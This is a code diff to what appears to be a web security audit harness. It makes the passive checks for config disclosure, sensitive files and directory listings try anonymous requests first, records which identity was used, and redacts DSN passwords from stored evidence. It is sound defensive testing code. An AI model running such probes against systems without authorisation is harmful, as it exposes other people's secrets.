+    _rt_auth_cap = runtime.get("auth_cap") if isinstance(runtime, dict) and isinstance(runtime.get("auth_cap"), dict) else {}
+    _needs_iso_anon = (
+        not isinstance(_rt_task_auth, dict)
+        or (str(_rt_task_auth.get("identity_id") or "").strip() not in ("", "anonymous"))
+        or (_rt_task_auth.get("anonymous") is False)
+        or (_rt_auth_cap.get("mode") not in (None, "", "stateless_or_none"))
+    )
+    _try_anon_first = (
+        os.environ.get("FX_PASSIVE_ANON_FIRST", "1").strip() != "0"
+        and attack in ("config_disclosure", "sensitive_file", "dir_listing")
+        and not task.get("requires_auth")
+        and not task.get("identity_id")
+        and not task.get("pin_session")
+        and callable(_iso_fn)
+        and _needs_iso_anon
+    )
     try:
-        resp = req_fn(method, endpoint, headers=req_headers, timeout=10, allow_redirects=(attack == "missing_headers"))
+        if _try_anon_first:
+            resp = _iso_fn(method, endpoint, headers=req_headers, timeout=10, allow_redirects=False)
+            used_anon_iso = True
+            if getattr(resp, "status_code", None) in (401, 403):
+                resp = req_fn(method, endpoint, headers=req_headers, timeout=10, allow_redirects=False)
+                used_anon_iso = False
+        else:
+            resp = req_fn(method, endpoint, headers=req_headers, timeout=10, allow_redirects=(attack == "missing_headers"))
     except Exception as exc:                                      # noqa: BLE001
         err_msg = f"passive audit request failed ({type(exc).__name__}): {auth.redact(str(exc))}"
         att = mk_att(task, method, endpoint, None, None, "", False, err_msg, source=f"passive:{attack}")
@@ -7564,7 +8066,8 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
         extra_ctx = {"session_cookie_names": l0_session_cookie_names}
     elif attack == "credential_in_asset" and isinstance(cred_login_proof, dict):
         extra_ctx = {"login_proof": dict(cred_login_proof)}
-    ctx = _build_ctx(task, actor_id=getattr(resp, "identity_used", None) or "anonymous",
+    eff_actor_id = "anonymous" if used_anon_iso else (getattr(resp, "identity_used", None) or "anonymous")
+    ctx = _build_ctx(task, actor_id=eff_actor_id,
                      req_method=method, req_url=endpoint, req_headers=req_headers,
                      resp=resp, runtime=runtime, extra=extra_ctx)
     if set_cookies:
@@ -7592,7 +8095,7 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
     # 文件/静态资源凭据原文仅供内存断言使用。审计、attempt 和 finding 共用脱敏观察，严禁明文密钥落盘。
     if attack == "sensitive_file":
         ev_body = str((verdict.get("proposition") or {}).get("observed") or reason)
-    elif attack in ("credential_in_asset", "token_storage"):
+    elif attack in ("credential_in_asset", "token_storage", "config_disclosure"):
         if attack == "token_storage":
             ev_body = str((verdict.get("proposition") or {}).get("observed") or reason)
         mask_pairs = [
@@ -7602,14 +8105,22 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
         ]
         ev_body = _scrub_cred_secrets(ev_body, mask_pairs)
         reason = _scrub_cred_secrets(reason, mask_pairs)
+        if attack == "config_disclosure":
+            _dsn_pw_re = re.compile(r"([a-zA-Z][a-zA-Z0-9+.-]*://[^:/@\s\"']+):([^@\s\"']+)@")
+            ev_body = _dsn_pw_re.sub(r"\1:<redacted>@", ev_body)
+            reason = _dsn_pw_re.sub(r"\1:<redacted>@", reason)
         if isinstance(verdict, dict) and isinstance(verdict.get("proposition"), dict):
             verdict = dict(verdict)
             verdict["proposition"] = {
-                pk: (_scrub_cred_secrets(pv, mask_pairs) if isinstance(pv, str) else pv)
+                pk: (
+                    _dsn_pw_re.sub(r"\1:<redacted>@", _scrub_cred_secrets(pv, mask_pairs))
+                    if (attack == "config_disclosure" and isinstance(pv, str))
+                    else (_scrub_cred_secrets(pv, mask_pairs) if isinstance(pv, str) else pv)
+                )
                 for pk, pv in verdict["proposition"].items()
             }
     ref, ln, lp = audit_fn(rundir, method=method, url=endpoint, status=st, body=ev_body[:600],
-                           identity=getattr(resp, "identity_used", None), source=f"passive:{attack}")
+                           identity=eff_actor_id, source=f"passive:{attack}")
     if (rundir and isinstance(st, int) and 200 <= st < 300
             and attack in ("config_disclosure", "sensitive_file") and raw_resp_text):
         ep_origin = contracts.url_origin(endpoint)
@@ -7657,6 +8168,7 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
                     continue
     all_ev_refs = [r for r in dict.fromkeys(([ref] if ref else []) + list(cred_probe_refs or [])) if r]
     att = mk_att(task, method, endpoint, None, st, ev_body[:200], bool(passed and supported), reason, source=f"passive:{attack}")
+    att["identity_used"] = eff_actor_id
     att.update(_verdict_attempt_fields(verdict))
     if isinstance(cred_login_proof, dict):
         att["login_proof"] = dict(cred_login_proof)
@@ -7678,6 +8190,7 @@ def run_passive_http_audit(task, attempts, runtime, *, attempts_out=None):
         response_short=ev_body, evidence_ref=ref, evidence_refs=all_ev_refs,
         source=f"harness:passive_http_audit:{attack}", reason=reason, verdict=verdict,
         extra_fields={
+            "identity_used": eff_actor_id,
             **({"source_ref": primary_source_ref} if attack == "cookie_flags" and primary_source_ref else {}),
             **({"headers_audit": headers_audit} if attack == "missing_headers" and headers_audit is not None else {}),
             **({"login_proof": dict(cred_login_proof)} if isinstance(cred_login_proof, dict) else {}),
